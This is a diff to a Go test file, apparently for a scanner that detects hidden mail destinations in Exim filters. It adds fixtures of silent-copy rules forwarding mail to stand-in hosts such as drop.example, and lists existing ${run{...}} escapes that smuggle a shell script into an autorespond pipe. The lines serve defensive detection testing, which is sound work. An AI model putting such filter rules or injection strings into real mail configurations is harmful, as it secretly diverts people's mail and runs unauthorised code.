@@ -53,6 +53,9 @@ func TestEximFilterHiddenDestinationsAreReported(t *testing.T) {
 		"trusted header":   {`pipe "/usr/local/cpanel/bin/autorespond $h_x-to:"`, pipe},
 		"trusted escape":   {`pipe "/usr/local/cpanel/bin/autorespond \"\\x24{run{/home/u/x.sh}}\""`, pipe},
 		"trusted literal":  {`pipe "/usr/local/cpanel/bin/autorespond \"\\N\\x24{run{/home/u/x.sh}}\""`, pipe},
+		"own local part":   {`unseen deliver "$local_part@drop.example"`, exfil},
+		"own domain part":  {`unseen deliver "$local_part@$domain.drop.example"`, exfil},
+		"local as domain":  {`unseen deliver "evil@$local_part"`, exfil},
 		"split in a word":  {`pipe /home/u/x(1).sh`, pipe},
 	} {
 		t.Run(name, func(t *testing.T) {
@@ -69,6 +72,10 @@ func TestEximFilterHiddenDestinationsAreReported(t *testing.T) {
 		"local part":     `unseen deliver "$local_part"`,
 		"own domain":     `unseen deliver "$local_part@$domain"`,
 		"braces":         `unseen deliver "${lc:$local_part}@${domain}"`,
+		"original":       `unseen deliver "$original_local_part@$original_domain"`,
+		"original brace": `unseen deliver "${original_local_part}@${original_domain}"`,
+		"lower case":     `unseen deliver "$local_part@${lc:$domain}"`,
+		"domain data":    `unseen deliver "$local_part_data@$domain_data"`,
 		"local suffix":   `unseen deliver "${local_part}-archive"`,
 		"cPanel folder":  `deliver "\"$local_part+Junk\"@$domain"`,
 		"own comment":    `unseen deliver "bob@example.com (Bob)"`,
